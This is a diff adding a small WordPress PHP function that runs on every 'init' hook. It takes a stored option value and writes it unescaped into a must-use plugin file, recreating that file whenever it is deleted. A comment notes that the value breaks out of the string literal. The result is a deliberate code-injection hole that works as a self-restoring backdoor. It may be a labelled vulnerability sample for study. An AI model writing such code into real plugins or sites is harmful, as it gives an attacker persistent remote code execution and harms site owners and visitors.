@@ -1,0 +1,10 @@
+<?php
+// Stored value spliced between quotes into a NEW .php file; the value breaks out of the literal.
+function q01_heal() {
+    $v = get_option('q01_cfg');
+    $f = WP_CONTENT_DIR . '/mu-plugins/q01.php';
+    if (!file_exists($f)) {
+        file_put_contents($f, "<?php\n\$q01 = '" . $v . "';\n");
+    }
+}
+add_action('init', 'q01_heal');
